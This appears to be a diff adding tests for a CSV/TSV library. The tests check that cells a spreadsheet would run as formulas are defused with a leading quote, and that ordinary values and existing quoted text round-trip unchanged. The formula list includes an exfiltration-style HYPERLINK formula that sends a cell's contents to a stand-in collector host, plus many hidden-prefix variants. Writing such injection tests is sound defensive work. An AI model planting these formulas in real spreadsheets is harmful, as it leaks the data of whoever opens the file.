@@ -46,6 +46,38 @@ describe('csv: RFC 4180 parse/stringify round trip', () => {
   });
 });
 
+describe('csv: cells a spreadsheet would run as a formula', () => {
+  const FORMULAS = [
+    '=HYPERLINK("https://collector.example/?x="&A2,"Open")', '=1+1', '+1+1', '-1+1', '- item', '@SUM(1)', '@SUM(1), @ann',
+    ' =1+1', '\u00a0=1+1', '\ufeff=1+1', '\u200b=1+1', '\u0000=1+1', '\t=1+1', '\r=1+1', '\n=1+1', '\ttext', '\rtext', '\ntext',
+    '\uff1d1+1', '\uff0b1+1', '\uff0d1+1', '\uff20SUM(1)',
+  ];
+
+  it.each([
+    ['CSV', stringifyCsv, ','],
+    ['TSV', stringifyTsv, '\t'],
+  ] as const)('%s: a quote in front makes them text, in the header too', (_name, stringify, delimiter) => {
+    for (const formula of FORMULAS) {
+      const text = stringify([[formula, 'b'], ['a', formula]]);
+      expect(text, JSON.stringify(formula)).toMatch(/^"?'/);
+      expect(text.slice(text.indexOf(`a${delimiter}`) + 2), JSON.stringify(formula)).toMatch(/^"?'/);
+    }
+  });
+
+  it('leaves numbers, people and ordinary text as they are', () => {
+    for (const plain of ['-5', '-5.25', '+33', '-1e+21', '@ann', '@ann, @bob.lee', "'quoted'", "'=1+1", "'-5", 'a=b', 'x - y', '']) {
+      expect(stringifyCsv([['x', plain]]).replace(/"/g, ''), plain).toBe(`x,${plain}\r\n`);
+      expect(parseCsv(stringifyCsv([['x', plain]]))[0], plain).toEqual(['x', plain]);
+    }
+  });
+
+  // A file of another program, or an export from before, may hold such a text of its own.
+  it('reads a leading quote as part of the text, in the header too', () => {
+    expect(parseCsv("'=1+1,b\r\n'- item,'=SUM(A1)\r\n")).toEqual([["'=1+1", 'b'], ["'- item", "'=SUM(A1)"]]);
+    expect(parseTsv("'=1+1\tb\r\n")).toEqual([["'=1+1", 'b']]);
+  });
+});
+
 describe('csv: TableRow[] <-> grid', () => {
   const cols: TableColumn[] = [
     { id: 'week', name: 'Week', type: 'text' },
